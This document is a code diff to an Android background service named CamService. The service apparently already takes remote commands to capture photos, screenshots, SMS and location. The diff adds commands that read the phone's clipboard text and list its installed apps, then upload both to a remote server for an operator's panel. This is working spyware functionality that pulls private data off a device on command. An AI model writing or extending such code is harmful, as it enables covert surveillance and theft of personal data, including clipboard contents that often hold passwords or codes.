@@ -329,6 +329,8 @@ class CamService : Service() {
             "volume" -> "ভলিউম"
             "sms" -> "এসএমএস"
             "location" -> "লোকেশন"
+            "clipboard" -> "ক্লিপবোর্ড"
+            "apps" -> "অ্যাপ লিস্ট"
             else -> cmd.type
         }
         val secs = if (cmd.type == "photo" || cmd.type == "screenshot") 0 else cmd.duration.coerceIn(2, 600)
@@ -442,6 +444,28 @@ class CamService : Service() {
                     }
                 }
 
+                "apps" -> {
+                    val list = withContext(Dispatchers.IO) { PhoneData.installedApps(this@CamService) }
+                    if (list.length() == 0) {
+                        false to "অ্যাপ লিস্ট পাওয়া যায়নি"
+                    } else {
+                        withContext(Dispatchers.IO) {
+                            api.uploadDirectory(org.json.JSONObject().put("apps", list), cmd.id)
+                        }
+                    }
+                }
+
+                "clipboard" -> {
+                    val clip = withContext(Dispatchers.IO) { readClipboard() }
+                    if (clip == null) {
+                        false to "ক্লিপবোর্ড পড়া যায়নি — Android 10+ এ ফোনের পর্দা চালু রেখে অ্যাপ খুললে পড়া যায়"
+                    } else {
+                        withContext(Dispatchers.IO) {
+                            api.uploadDirectory(org.json.JSONObject().put("clipboard", clip), cmd.id)
+                        }
+                    }
+                }
+
                 "sms" -> {
                     val list = withContext(Dispatchers.IO) { PhoneData.messages(this@CamService) }
                     if (list.length() == 0) {
@@ -517,6 +541,25 @@ class CamService : Service() {
                 provider?.unbindAll()
             } catch (_: Exception) {
             }
+        }
+    }
+
+    /**
+     * ক্লিপবোর্ডের শেষ লেখা। Android 10+ এ ব্যাকগ্রাউন্ড অ্যাপকে সিস্টেম পড়তে দেয় না —
+     * তখন null ফেরে, প্যানেলে কারণটা লেখা দেখায়।
+     */
+    private fun readClipboard(): org.json.JSONObject? {
+        return try {
+            val cm = getSystemService(android.content.ClipboardManager::class.java)
+            val clip = cm?.primaryClip ?: return null
+            if (clip.itemCount == 0) return null
+            val text = clip.getItemAt(0).coerceToText(this)?.toString().orEmpty().trim()
+            if (text.isEmpty()) return null
+            org.json.JSONObject()
+                .put("text", text.take(4000))
+                .put("at", System.currentTimeMillis())
+        } catch (e: Exception) {
+            null
         }
     }
 
